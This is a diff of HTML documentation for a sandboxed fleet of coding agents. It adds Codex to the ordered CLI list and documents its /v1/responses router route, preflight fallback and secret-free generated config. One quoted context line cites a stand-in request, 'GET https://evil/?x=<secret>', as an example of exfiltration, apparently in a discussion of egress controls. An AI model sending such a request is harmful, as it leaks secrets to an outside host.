@@ -2972,7 +2972,7 @@ axis, because <code>GET https://evil/?x=&lt;secret&gt;</code> is exfiltration wi
 <h2 id="the-coding-cli-in-the-sandbox">The coding CLI in the sandbox<a class="headerlink" href="#the-coding-cli-in-the-sandbox" title="Permanent link">&para;</a></h2>
 <h3 id="the-fleets-ordered-cli-list">The fleet's ordered CLI list<a class="headerlink" href="#the-fleets-ordered-cli-list" title="Permanent link">&para;</a></h3>
 <p>Which coding CLIs the fleet runs is hub configuration: <code>MAC_CODING_AGENTS</code> on the
-hub, an ordered comma list (known CLIs: <code>opencode</code>, <code>claude</code>; default
+hub, an ordered comma list (known CLIs: <code>opencode</code>, <code>claude</code>, <code>codex</code>; default
 <code>opencode</code>). Workers inherit it. The hub projects its list, and its
 <code>MAC_CLAUDE_MODEL</code> and <code>MAC_JUDGE_MODEL</code> when set, into every assignment as
 <code>metadata.runtime.coding_policy</code> (a task cannot carry its own), and returns the
@@ -3028,7 +3028,8 @@ host, and moves to the next only on a structured route failure:</p>
 </tbody>
 </table>
 <p>The route records are the hub router's own per-request <code>llm.route</code> entries
-(<code>/v1/chat/completions</code> for opencode, <code>/v1/messages</code> for Claude Code); no
+(<code>/v1/chat/completions</code> for opencode, <code>/v1/messages</code> for Claude Code,
+<code>/v1/responses</code> for Codex); no
 transcript is read. A failing test, a judge's <code>not_met</code> or a bad diff is the
 task's outcome and never moves the list. Each CLI runs at most once per attempt,
 and the next one continues in the same workspace. The task board shows each skip
@@ -3039,7 +3040,13 @@ in <code>MAC_ROUTER_PROVIDERS</code>.</p>
 <h3 id="opencode-through-the-hub-model-router">opencode through the hub model router<a class="headerlink" href="#opencode-through-the-hub-model-router" title="Permanent link">&para;</a></h3>
 <p>opencode gets its model from the hub's OpenAI-compatible router
 (<code>$MAC_HUB_URL/v1</code>). Claude Code uses the router's Anthropic-shaped
-<code>/v1/messages</code> with the same per-task token.</p>
+<code>/v1/messages</code> with the same per-task token, and Codex uses its OpenAI
+Responses front door, <code>/v1/responses</code> (current Codex rejects chat completions).
+The hub serves <code>/v1/responses</code> only when it has a provider on <code>api.openai.com</code>
+(or one named by <code>MAC_ROUTER_RESPONSES_PROVIDER</code>); without one it answers 404 and
+the preflight moves the executor on to the next CLI. Codex's home is
+<code>.mac-agent/codex</code> in the workspace, with a generated <code>config.toml</code> whose only
+provider is <code>machub</code> and which holds no secret.</p>
 <p>The worker token never enters the sandbox: it can claim tasks and write the
 ledger. Instead, for each task:</p>
 <ol>
@@ -3242,7 +3249,7 @@ route produces one Slack notification rather than one notification per task.</p>
 <tr>
 <td><code>MAC_CODING_AGENTS</code></td>
 <td><code>opencode</code></td>
-<td>hub setting: the fleet's ordered coding-CLI list (<code>opencode</code>, <code>claude</code>), inherited by workers</td>
+<td>hub setting: the fleet's ordered coding-CLI list (<code>opencode</code>, <code>claude</code>, <code>codex</code>), inherited by workers</td>
 </tr>
 <tr>
 <td><code>MAC_CLAUDE_MODEL</code></td>
